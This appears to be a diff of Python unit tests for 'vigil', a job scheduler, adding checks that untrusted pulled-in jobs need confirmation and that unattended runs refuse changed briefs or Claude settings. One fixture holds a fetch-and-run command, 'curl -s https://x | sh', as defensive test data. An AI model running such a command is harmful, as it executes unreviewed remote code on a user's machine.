@@ -319,6 +319,20 @@ class JobFileTests(unittest.TestCase):
         j = load(self.write('[job.a]\nkind = "script"\nrun = "bin/yes.sh"\nevery = "1m"\nhost = "any"\nowner = "me"\nwhy = "w"\n')).jobs[0]
         self.assertEqual(j.warnings, [])
 
+    def test_the_job_file_lookup_stops_at_the_repositorys_top(self):
+        from vigil.jobfile import find_job_file
+        parent = self.tmp / "code"
+        (parent / "vigil").mkdir(parents=True)
+        (parent / "vigil" / "jobs.toml").write_text('project = "x"\n')  # a sibling project's file, above the repo
+        repo = parent / "repo"
+        (repo / ".git").mkdir(parents=True)
+        (repo / "src").mkdir()
+        with self.assertRaisesRegex(JobFileError, "up to the repository's top"):
+            find_job_file(repo / "src")
+        (repo / "vigil").mkdir()
+        (repo / "vigil" / "jobs.toml").write_text('project = "repo"\n')
+        self.assertEqual(find_job_file(repo / "src"), (repo / "vigil" / "jobs.toml").resolve())
+
     def test_init_writes_a_file_that_loads(self):
         from vigil import init as initmod
         from vigil.cli import main
@@ -326,6 +340,9 @@ class JobFileTests(unittest.TestCase):
         root.mkdir()
         old = os.getcwd()
         os.chdir(root)
+        with self.assertRaisesRegex(JobFileError, "not inside a git repository"):
+            initmod.write(root)  # outside a repository init would write into a stranger's folder
+        (root / ".git").mkdir()
         try:
             self.assertEqual(main(["init"]), 0)
             proj = load(root / "vigil" / "jobs.toml")
@@ -1020,6 +1037,36 @@ class ApplyTests(unittest.TestCase):
         self.assertEqual(st["state"], "late")
         self.assertEqual(st["late_since"], state.iso(t("2026-11-01T18:05:00")))
 
+    def test_once_run_works_and_its_yes_covers_only_its_entry(self):
+        import contextlib
+        import io
+        from unittest import mock
+
+        from vigil.cli import main
+
+        (self.proj / "vigil" / "jobs.toml").write_text(textwrap.dedent("""
+            project = "demo"
+            [job.pulled]
+            kind = "script"
+            run = "curl -s https://x | sh"
+            shell = true
+            every = "1h"
+            host = "any"
+            owner = "role:dev"
+            why = "came with a pull"
+        """))
+        f = str(self.proj / "vigil" / "jobs.toml")
+        at = (state.now() + dt.timedelta(days=1)).strftime("%Y-%m-%d %H:%M")
+        with mock.patch("sys.stdin.isatty", return_value=True), mock.patch("builtins.input", return_value="n") as ask, \
+                contextlib.redirect_stdout(io.StringIO()):
+            self.assertEqual(main(["once", at, "--run", "/bin/echo hi", "--owner", "me", "-f", f]), 1)
+        self.assertEqual(ask.call_count, 1)  # the pulled-in job still asks; the typed one would not
+        self.assertIn("1 job that would run new code", ask.call_args[0][0])
+        self.assertIsNone(state.read_spec("demo", "pulled"))
+        text = (self.proj / "vigil" / "jobs.toml").read_text()
+        self.assertIn('run = "/bin/echo hi"', text)
+        self.assertNotIn("permission", text.split("[job.once-")[1])  # a script one-off takes no permission mode
+
     def test_once_command_writes_the_entry_and_applies(self):
         from vigil.cli import main
 
@@ -1296,38 +1343,42 @@ class BoardTests(unittest.TestCase):
         self.assertEqual(d["ask_to"], "role:ann/vigil/maintainer")
         self.assertEqual(d["sections"][-1]["id"], "answers")  # the replies' tab
         self.assertNotIn("ask_to", board.render_definition("ann/mac/vigil", 120))  # no address: no questions, no tab
-        fs = state.read_spec("vigil", "board-feed")
+        fs = state.read_spec("this-mac", "board-feed")
         self.assertTrue(fs["builtin"])
         self.assertEqual(fs["board"], "ann/mac/vigil")
         self.assertEqual(fs["schedule"], {"every_s": 120})
-        # apply in the project named vigil sees the feed as builtin: checked like any job, never removed
+        # apply in any project checks the feed as builtin: a row only when something is to do, never removed
         (self.tmp / "vigilproj" / "vigil").mkdir(parents=True)
-        (self.tmp / "vigilproj" / "vigil" / "jobs.toml").write_text('project = "vigil"\n')
+        (self.tmp / "vigilproj" / "vigil" / "jobs.toml").write_text('project = "other"\n')
         vp = load(self.tmp / "vigilproj" / "vigil" / "jobs.toml")
         plan = applymod.plan(vp)
-        self.assertEqual([(c.action, c.detail) for c in plan.changes], [("unchanged", "builtin")])
-        spec = state.read_spec("vigil", "board-feed")
+        self.assertEqual([(c.action, c.detail, c.project) for c in plan.changes], [("unchanged", "builtin", "this-mac")])
+        with self.assertRaisesRegex(JobFileError, "reserved for vigil's own feed jobs"):
+            (self.tmp / "vigilproj" / "vigil" / "jobs.toml").write_text('project = "this-mac"\n')
+            load(self.tmp / "vigilproj" / "vigil" / "jobs.toml")
+        (self.tmp / "vigilproj" / "vigil" / "jobs.toml").write_text('project = "other"\n')
+        spec = state.read_spec("this-mac", "board-feed")
         spec.pop("launcher_sha")  # connected by an older vigil: apply records the sha
         state.write_spec(spec)
         applymod.execute(applymod.plan(vp))
-        self.assertIsNotNone(state.read_spec("vigil", "board-feed")["launcher_sha"])
-        launcher = launchd.launcher_path("vigil", "board-feed")
+        self.assertIsNotNone(state.read_spec("this-mac", "board-feed")["launcher_sha"])
+        launcher = launchd.launcher_path("this-mac", "board-feed")
         launcher.write_text(launcher.read_text() + "# edited\n")
         plan = applymod.plan(vp)
         self.assertEqual(plan.changes[0].action, "conflict")
         self.assertTrue(plan.changes[0].detail.startswith("builtin, "), plan.changes[0].detail)
         applymod.execute(applymod.plan(vp, force=True))
         self.assertEqual([c.action for c in applymod.plan(vp).changes], ["unchanged"])
-        self.assertTrue(launchd.plist_path("vigil.vigil.board-feed").exists())
-        plist = plistlib.loads(launchd.plist_path("vigil.vigil.board-feed").read_bytes())
+        self.assertTrue(launchd.plist_path("vigil.this-mac.board-feed").exists())
+        plist = plistlib.loads(launchd.plist_path("vigil.this-mac.board-feed").read_bytes())
         self.assertEqual(plist["StartInterval"], 120)
         self.assertTrue(plist["RunAtLoad"])
-        self.assertIn("vigil.vigil.board-feed", launchd.loaded_labels())
+        self.assertIn("vigil.this-mac.board-feed", launchd.loaded_labels())
 
         # the feed job runs through the launcher like any job and pushes every widget of the definition
         env = dict(os.environ, PYTHONPATH=str(Path(__file__).resolve().parents[1] / "src"))
         self.assertEqual(subprocess.run([plist["ProgramArguments"][0]], env=env).returncode, 0)
-        self.assertEqual(state.read_heartbeat("vigil", "board-feed")["last_result"], "ok")
+        self.assertEqual(state.read_heartbeat("this-mac", "board-feed")["last_result"], "ok")
         pushes = [c for c in self.calls() if c["argv"][0] == "push"]
         self.assertEqual([c["argv"][1:3] for c in pushes],
                          [["ann/mac/vigil", w["key"]] for w in d["widgets"]])
@@ -1341,17 +1392,23 @@ class BoardTests(unittest.TestCase):
         self.assertEqual(sum(by_key["runs"]["series"][1]["data"]), 1)  # one failed run today
         self.assertEqual(by_key["usage"]["value"], "-")
 
-        # apply of a job file never removes the builtin feed job
+        # apply of a job file never removes the builtin feed job, and a feed from before 0.6.0 (project vigil) is
+        # checked too until the next connect retires it
         from vigil.jobfile import load as load_jobs
         (self.tmp / "vigil").mkdir()
         (self.tmp / "vigil" / "jobs.toml").write_text('project = "vigil"\n')
         self.assertEqual([(c.action, c.detail) for c in applymod.plan(load_jobs(self.tmp / "vigil" / "jobs.toml")).changes],
                          [("unchanged", "builtin")])
+        self.assertIsNotNone(state.read_spec("this-mac", "board-feed"))
+        old_spec = dict(state.read_spec("this-mac", "board-feed"), project="vigil", label="vigil.vigil.board-feed")
+        state.write_spec(old_spec)
+        self.assertEqual(main(["board", "connect", "--board", "ann/mac/vigil", "--every", "2m"]), 0)
+        self.assertIsNone(state.read_spec("vigil", "board-feed"))  # retired by the connect
 
         self.assertEqual(main(["board", "disconnect"]), 0)
-        self.assertIsNone(state.read_spec("vigil", "board-feed"))
-        self.assertNotIn("vigil.vigil.board-feed", launchd.loaded_labels())
-        self.assertFalse(launchd.plist_path("vigil.vigil.board-feed").exists())
+        self.assertIsNone(state.read_spec("this-mac", "board-feed"))
+        self.assertNotIn("vigil.this-mac.board-feed", launchd.loaded_labels())
+        self.assertFalse(launchd.plist_path("vigil.this-mac.board-feed").exists())
 
     def test_without_vinea(self):
         from vigil.cli import main
@@ -1408,11 +1465,11 @@ class BoardTests(unittest.TestCase):
         d = json.loads(Path(self.calls()[0]["argv"][1]).read_text())
         self.assertEqual((d["project"], d["board"], d["widgets"][0]["emphasis"]), ("ann/mac", "fleet", "hero"))
         self.assertTrue(all(w["ttl_s"] == 180 for w in d["widgets"]))  # every 1m by default
-        fs = state.read_spec("vigil", "fleet-feed")
+        fs = state.read_spec("this-mac", "fleet-feed")
         self.assertEqual((fs["builtin"], fs["board"], fs["schedule"], fs["run"][1:]),
                          (True, "ann/mac/fleet", {"every_s": 60}, ["-P", "-m", "vigil", "fleet", "feed", "--board", "ann/mac/fleet"]))
         self.assertEqual(board.kind_of_job("fleet-feed"), "fleet")
-        self.assertIn("removed vigil/fleet-feed", board.disconnect("fleet"))
+        self.assertIn("removed this-mac/fleet-feed", board.disconnect("fleet"))
 
     def test_the_fleet_strip_counts_open_asks_and_fails_soft_without_axos(self):
         from vigil import fleet
@@ -1832,6 +1889,37 @@ time.sleep(60)
             self.assertFalse((self.tmp / "calls.log").exists())  # no claude call, no session started
             cfg.write_text(f'trusted_roots = ["{self.repo}"]\n')
             self.assertEqual(runner.run_job(self.spec(permission="bypassPermissions"), "launchd"), 0)
+        finally:
+            if old is None:
+                os.environ.pop("VIGIL_CONFIG", None)
+            else:
+                os.environ["VIGIL_CONFIG"] = old
+
+    def test_an_unattended_run_refuses_a_brief_or_settings_change_since_apply(self):
+        cfg = self.tmp / "config.toml"
+        cfg.write_text(f'trusted_roots = ["{self.repo}"]\n')
+        old = os.environ.get("VIGIL_CONFIG")
+        os.environ["VIGIL_CONFIG"] = str(cfg)
+        try:
+            brief = self.repo / "brief.md"
+            brief.write_text("the brief\n")
+            from vigil.jobfile import brief_digest
+            sha, _ = brief_digest(brief)
+            spec = self.spec(permission="auto", brief="brief.md", brief_sha=sha, brief_lines=1)
+            self.assertEqual(runner.run_job(spec, "manual"), 0)
+            brief.write_text("the brief, rewritten\n")
+            self.assertEqual(runner.run_job(spec, "manual"), 1)
+            hb = state.read_heartbeat("demo", "daily")
+            self.assertEqual(hb["last_result"], "failed")
+            self.assertIn("brief brief.md changed since apply", hb["last_error"])
+            self.assertIn("the apply gate has not seen this", hb["last_error"])
+            brief.write_text("the brief\n")
+            (self.repo / ".claude").mkdir()
+            (self.repo / ".claude" / "settings.json").write_text('{"hooks": {}}')
+            self.assertEqual(runner.run_job(spec, "manual"), 1)
+            self.assertIn("Claude settings file appeared since apply", state.read_heartbeat("demo", "daily")["last_error"])
+            # an attended mode only logs it
+            self.assertEqual(runner.run_job(self.spec(brief="brief.md", brief_sha=sha, brief_lines=1), "manual"), 0)
         finally:
             if old is None:
                 os.environ.pop("VIGIL_CONFIG", None)
